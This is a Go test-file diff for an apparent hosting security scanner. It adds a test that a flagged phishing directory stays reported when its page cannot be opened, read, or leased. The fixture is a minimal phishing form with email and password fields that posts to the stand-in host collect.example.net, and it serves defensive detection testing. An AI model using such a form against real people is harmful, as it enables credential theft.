@@ -7,6 +7,7 @@ import (
 	"fmt"
 	"maps"
 	"os"
+	"os/signal"
 	"path/filepath"
 	"slices"
 	"strings"
@@ -17,6 +18,7 @@ import (
 	"github.com/pidginhost/csm/internal/alert"
 	"github.com/pidginhost/csm/internal/config"
 	"github.com/pidginhost/csm/internal/state"
+	"golang.org/x/sys/unix"
 )
 
 // unreadPathHost runs one check through the runner and the store.
@@ -121,6 +123,70 @@ func TestUnreadPhishingPathKeepsOnlyItsFindings(t *testing.T) {
 				t.Errorf("the whole check counts as incomplete: %v", got)
 			}
 		})
+	}
+}
+
+// The finding of a suspected phishing directory names the directory, but its
+// proof is a page inside. An account that keeps the page from being read must
+// not clear it.
+func TestUnreadPageKeepsItsPhishingDirectory(t *testing.T) {
+	for _, tc := range []string{"open", "read", "lease"} {
+		t.Run(tc, func(t *testing.T) {
+			root := t.TempDir()
+			withAccountHomeRoots(t, root)
+			dir := filepath.Join(root, "alice/public_html/WashingtonGolf")
+			page := filepath.Join(dir, "invite.html")
+			mustWrite(t, page, `<form action="https://collect.example.net/p"><input type="email"><input type="password"></form>`)
+			fixed := filepath.Join(root, "alice/public_html/WashingtonTennis")
+			mustWrite(t, filepath.Join(fixed, "invite.html"), "<p>clean</p>")
+			h := newUnreadPathHost(t, "phishing", CheckPhishing)
+			// Without the failure the scan reports the directory again.
+			wantFiles(t, h.scan(t, "phishing_directory", dir, fixed))
+			if !hasFindingPath(h.st.LatestFindings(), "phishing_directory", dir) {
+				t.Fatal("the page is not a phishing page")
+			}
+			if tc == "lease" {
+				holdLease(t, page)
+			} else {
+				withMockOS(t, &mockOS{
+					readDir: os.ReadDir, stat: os.Stat, lstat: os.Lstat,
+					open: func(name string) (*os.File, error) {
+						switch {
+						case name != page:
+							return os.Open(name)
+						case tc == "read":
+							// A write-only file opens, but does not read.
+							return os.OpenFile(name, os.O_WRONLY, 0)
+						}
+						return nil, &os.PathError{Op: "open", Path: name, Err: syscall.EIO}
+					},
+				})
+			}
+			for range stuckCheckRuns {
+				wantFiles(t, h.scan(t, "phishing_directory", dir, fixed, filepath.Join(root, "bob/public_html/WashingtonGolf")), dir)
+			}
+			if got := SitesStayingUnread(); len(got) != 1 || len(got[page]) != 1 {
+				t.Errorf("reported %v, want %s", got, page)
+			}
+		})
+	}
+}
+
+// holdLease keeps nonblocking opens of path out until the test ends.
+func holdLease(t *testing.T, path string) {
+	t.Helper()
+	f, err := os.Open(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	signal.Ignore(unix.SIGIO)
+	t.Cleanup(func() {
+		_, _ = unix.FcntlInt(f.Fd(), unix.F_SETLEASE, unix.F_UNLCK)
+		_ = f.Close()
+		signal.Reset(unix.SIGIO)
+	})
+	if _, err := unix.FcntlInt(f.Fd(), unix.F_SETLEASE, unix.F_WRLCK); err != nil {
+		t.Skipf("no lease support: %v", err)
 	}
 }
 
